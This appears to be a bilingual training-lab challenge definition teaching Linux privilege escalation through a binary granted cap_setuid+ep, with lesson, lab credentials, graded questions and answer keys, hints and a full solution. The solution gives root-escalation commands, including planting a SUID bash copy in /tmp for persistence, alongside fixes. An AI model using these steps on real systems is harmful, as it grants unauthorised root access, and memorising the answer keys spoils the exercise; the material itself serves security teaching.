@@ -1,0 +1,217 @@
+id: pe08-capability
+path: privesc
+area: privesc
+level: medio
+score: 5
+order: 8
+tags: [privesc, capabilities, setcap, cap-setuid]
+guides: [linux-base, privesc-linux, report]
+cwes: [250, 732]
+title: {it: "PE08 · Da utente a root con una Linux capability", en: "PE08 · From user to root via a Linux capability"}
+summary:
+  it: "Un binario non-SUID porta la capability cap_setuid+ep: chi lo esegue può chiamare setuid(0) e diventare root. Lo scopri con getcap."
+  en: "A non-SUID binary carries the cap_setuid+ep capability: whoever runs it can call setuid(0) and become root. You find it with getcap."
+lesson:
+  it: |
+    ## Le Linux file capabilities
+    Dai tempi di Linux 2.2 i poteri di root sono spezzati in tanti **capability** distinte
+    (`CAP_NET_BIND_SERVICE`, `CAP_SETUID`, `CAP_DAC_OVERRIDE`…). L'idea è dare a un programma **solo** il
+    potere che gli serve invece dell'intero root. Le capability si possono attaccare a un file con
+    **`setcap`** e si leggono con **`getcap`**:
+    ```
+    setcap cap_net_bind_service+ep /usr/bin/mioserver   # può aprire la porta 80 senza essere root
+    getcap -r / 2>/dev/null                              # elenca tutti i file con capability
+    ```
+    I suffissi contano: `+ep` significa **e**ffective + **p**ermitted, cioè la capability è attiva
+    appena il programma parte.
+
+    ## Perché cap_setuid è pericolosa quanto il SUID
+    `CAP_SETUID` permette a un processo di **cambiare il proprio UID**, incluso diventare **UID 0 (root)**.
+    Un binario con `cap_setuid+ep` **non** ha il bit SUID (in `ls -l` non vedi la `s`), ma appena parte può
+    chiamare `setuid(0)` e proseguire **come root**. Se quel binario è — o lancia — una shell, chiunque possa
+    eseguirlo ottiene root esattamente come con un SUID root. La capability è invisibile ai controlli classici
+    sui bit SUID: va cercata apposta.
+
+    ## Come si procede
+    ```
+    getcap -r / 2>/dev/null          # enumera i file con capability
+    # /opt/capsh cap_setuid=ep
+    ls -l /opt/capsh                 # -rwxr-xr-x : NON è SUID, eppure è dirottabile
+    /opt/capsh                       # setuid(0) interno -> shell di root
+    ```
+    È un difetto di **privilegi non necessari / permessi errati** (CWE-250 *Execution with Unnecessary
+    Privileges*, CWE-732 *Incorrect Permission Assignment for Critical Resource*).
+
+    La guida *Privilege escalation Linux* ha la checklist completa: dopo i binari SUID, le capability sono
+    tra le prime voci.
+  en: |
+    ## Linux file capabilities
+    Since Linux 2.2 root's powers are split into many separate **capabilities**
+    (`CAP_NET_BIND_SERVICE`, `CAP_SETUID`, `CAP_DAC_OVERRIDE`…). The idea is to give a program **only** the
+    power it needs instead of full root. Capabilities can be attached to a file with **`setcap`** and read
+    with **`getcap`**:
+    ```
+    setcap cap_net_bind_service+ep /usr/bin/myserver    # can bind port 80 without being root
+    getcap -r / 2>/dev/null                             # list every file with capabilities
+    ```
+    The suffixes matter: `+ep` means **e**ffective + **p**ermitted, i.e. the capability is active as soon
+    as the program starts.
+
+    ## Why cap_setuid is as dangerous as SUID
+    `CAP_SETUID` lets a process **change its own UID**, including becoming **UID 0 (root)**.
+    A binary with `cap_setuid+ep` does **not** have the SUID bit (you won't see the `s` in `ls -l`), but
+    as soon as it starts it can call `setuid(0)` and keep running **as root**. If that binary is — or
+    spawns — a shell, anyone able to run it gets root exactly as with a SUID-root binary. The capability
+    is invisible to the classic SUID-bit checks: you have to look for it on purpose.
+
+    ## How to proceed
+    ```
+    getcap -r / 2>/dev/null          # enumerate files with capabilities
+    # /opt/capsh cap_setuid=ep
+    ls -l /opt/capsh                 # -rwxr-xr-x : NOT SUID, yet hijackable
+    /opt/capsh                       # internal setuid(0) -> root shell
+    ```
+    It is a flaw of **unnecessary privileges / incorrect permissions** (CWE-250 *Execution with Unnecessary
+    Privileges*, CWE-732 *Incorrect Permission Assignment for Critical Resource*).
+
+    The *Linux privilege escalation* guide has the full checklist: after SUID binaries, capabilities are
+    among the first items.
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul nodo di manutenzione della *Ditta Morandi*, **10.66.38.10**,
+    con le credenziali **utente / utente**.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. trova un binario a cui è stata assegnata una **Linux capability** pericolosa, sfruttala e **diventa root**;
+    3. leggi la flag finale (`/root/root.txt`) e annota **quale capability** hai sfruttato e **con quale comando**
+       l'hai scoperta.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s maintenance node, **10.66.38.10**, with the
+    credentials **utente / utente**.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. find a binary that was granted a dangerous **Linux capability**, abuse it and **become root**;
+    3. read the final flag (`/root/root.txt`) and note **which capability** you abused and **with which command**
+       you discovered it.
+networks:
+  - {name: lan, subnet: 10.66.38.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.38.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root", en: "Root"}, points: 30, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: meccanismo, points: 5, prompt: {it: "Quale meccanismo (non il SUID) fa girare /opt/capsh con i poteri di root?", en: "Which mechanism (not SUID) makes /opt/capsh run with root powers?"}, answers: ["cap_setuid", "cap_setuid+ep", "file capability", "linux capability", "capability", "setcap", "re:(file.?)?capabilit", "re:cap_setuid", "re:setcap", "re:getcap"]}
+  - {id: scoperta, points: 5, prompt: {it: "Con quale comando elenchi i file che portano una capability?", en: "Which command lists the files that carry a capability?"}, answers: ["getcap", "getcap -r /", "getcap -r / 2>/dev/null", "re:getcap"]}
+  - {id: pericolo, points: 5, prompt: {it: "Perché cap_setuid è pericolosa quanto il SUID? (cosa consente di fare)", en: "Why is cap_setuid as dangerous as SUID? (what does it allow)"}, answers: ["setuid(0)", "diventare root", "become root", "uid 0", "setuid 0", "re:setuid.?0", "re:uid.?0", "re:root", "re:privileg"]}
+hints:
+  - {cost: 3, text: {it: "I bit SUID non sono l'unico modo di avere poteri di root. Enumera le **capability** dei file: `getcap -r / 2>/dev/null`. Spicca `/opt/capsh`.", en: "SUID bits are not the only way to hold root powers. Enumerate file **capabilities**: `getcap -r / 2>/dev/null`. `/opt/capsh` stands out."}}
+  - {cost: 5, text: {it: "`/opt/capsh` porta `cap_setuid=ep`: può cambiare il proprio UID a 0. Non è SUID (`ls -l` non mostra la `s`), ma al suo interno chiama `setuid(0)`.", en: "`/opt/capsh` carries `cap_setuid=ep`: it can change its own UID to 0. It is not SUID (`ls -l` shows no `s`), but internally it calls `setuid(0)`."}}
+  - {cost: 8, text: {it: "Eseguilo e sei in un contesto uid 0: `/opt/capsh` ti dà una shell di root. Da lì `id; cat /root/root.txt`. Senza tty puoi anche fare `printf 'id; cat /root/root.txt\\n' | /opt/capsh`.", en: "Run it and you are in a uid-0 context: `/opt/capsh` drops you into a root shell. From there `id; cat /root/root.txt`. With no tty you can also do `printf 'id; cat /root/root.txt\\n' | /opt/capsh`."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.38.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # accenna a un helper /opt/capsh con una "capability"
+    id                              # utente normale: nessun gruppo speciale, niente sudo
+    ```
+
+    ## 2. Enumera le capability
+    I bit SUID (`find / -perm -4000 ...`) qui non trovano nulla di utile. Le **capability** sono un canale
+    separato: cercale con `getcap`.
+    ```
+    getcap -r / 2>/dev/null
+    # /opt/capsh cap_setuid=ep
+    ls -l /opt/capsh
+    # -rwxr-xr-x 1 root root ...   -> NON è SUID (nessuna 's'), eppure è sfruttabile
+    ```
+    `cap_setuid=ep` significa che `/opt/capsh` ha la capability **CAP_SETUID** attiva (effective+permitted):
+    può cambiare il proprio UID, root incluso.
+
+    ## 3. Diventa root
+    Il binario, appena parte, chiama `setuid(0)` e poi lancia una shell: eseguirlo ti mette in un contesto
+    uid 0.
+    ```
+    /opt/capsh
+    id                              # uid=0(root) gid=0(root)
+    cat /root/root.txt
+    ```
+    Senza un terminale interattivo (es. dallo script di verifica) la shell legge comunque i comandi da stdin:
+    ```
+    printf 'id; cat /root/root.txt\n' | /opt/capsh
+    # uid=0(root) ...  seguito dalla flag di root
+    ```
+    Per una shell di root stabile puoi anche farti copiare una bash SUID da questo contesto:
+    ```
+    printf 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash\n' | /opt/capsh
+    /tmp/rootbash -p -c 'id; cat /root/root.txt'
+    ```
+
+    ## Perché succede e come si corregge
+    - **Capability troppo potente** (CWE-250/732): `cap_setuid` su un programma che lancia una shell è
+      equivalente a un SUID root — regala root a chiunque possa eseguirlo, ma è più subdola perché i bit SUID
+      non la mostrano. Rimedio: **non** mettere mai `cap_setuid` su un binario general-purpose o che apre una
+      shell.
+    - **Minimo privilegio**: concedere solo la capability davvero necessaria (p.es. `cap_net_bind_service`
+      per aprire una porta bassa), non il potere di diventare root.
+    - **Audit e bonifica**: controlla periodicamente con `getcap -r / 2>/dev/null`; togli la capability con
+      `setcap -r /opt/capsh` (o `setcap -r` sul file); fai girare il task privilegiato da un servizio dedicato.
+    - **Contenimento**: restringi le capability del processo/container (bounding set, `--cap-drop`) e usa un
+      profilo **seccomp** per vietare le syscall `setuid`/`setgid` dove non servono.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.38.10          # password: utente
+    cat ~/user.txt
+    cat ~/LEGGIMI.txt               # mentions an /opt/capsh helper with a "capability"
+    id                              # a normal user: no special groups, no sudo
+    ```
+
+    ## 2. Enumerate capabilities
+    SUID bits (`find / -perm -4000 ...`) turn up nothing useful here. **Capabilities** are a separate
+    channel: look for them with `getcap`.
+    ```
+    getcap -r / 2>/dev/null
+    # /opt/capsh cap_setuid=ep
+    ls -l /opt/capsh
+    # -rwxr-xr-x 1 root root ...   -> NOT SUID (no 's'), yet exploitable
+    ```
+    `cap_setuid=ep` means `/opt/capsh` has the **CAP_SETUID** capability active (effective+permitted): it
+    can change its own UID, root included.
+
+    ## 3. Become root
+    As soon as it starts, the binary calls `setuid(0)` and then spawns a shell: running it puts you in a
+    uid-0 context.
+    ```
+    /opt/capsh
+    id                              # uid=0(root) gid=0(root)
+    cat /root/root.txt
+    ```
+    Without an interactive terminal (e.g. from the verification script) the shell still reads commands from
+    stdin:
+    ```
+    printf 'id; cat /root/root.txt\n' | /opt/capsh
+    # uid=0(root) ...  followed by the root flag
+    ```
+    For a stable root shell you can also have it copy a SUID bash from this context:
+    ```
+    printf 'cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash\n' | /opt/capsh
+    /tmp/rootbash -p -c 'id; cat /root/root.txt'
+    ```
+
+    ## Why it happens and how to fix it
+    - **Over-powerful capability** (CWE-250/732): `cap_setuid` on a program that spawns a shell is
+      equivalent to SUID root — it hands root to anyone who can run it, but it is sneakier because the SUID
+      bits don't show it. Fix: **never** put `cap_setuid` on a general-purpose or shell-spawning binary.
+    - **Least privilege**: grant only the capability actually needed (e.g. `cap_net_bind_service` to bind a
+      low port), not the power to become root.
+    - **Audit and clean up**: check periodically with `getcap -r / 2>/dev/null`; drop the capability with
+      `setcap -r /opt/capsh`; run the privileged task from a dedicated service.
+    - **Containment**: restrict the process/container capabilities (bounding set, `--cap-drop`) and use a
+      **seccomp** profile to forbid the `setuid`/`setgid` syscalls where they are not needed.
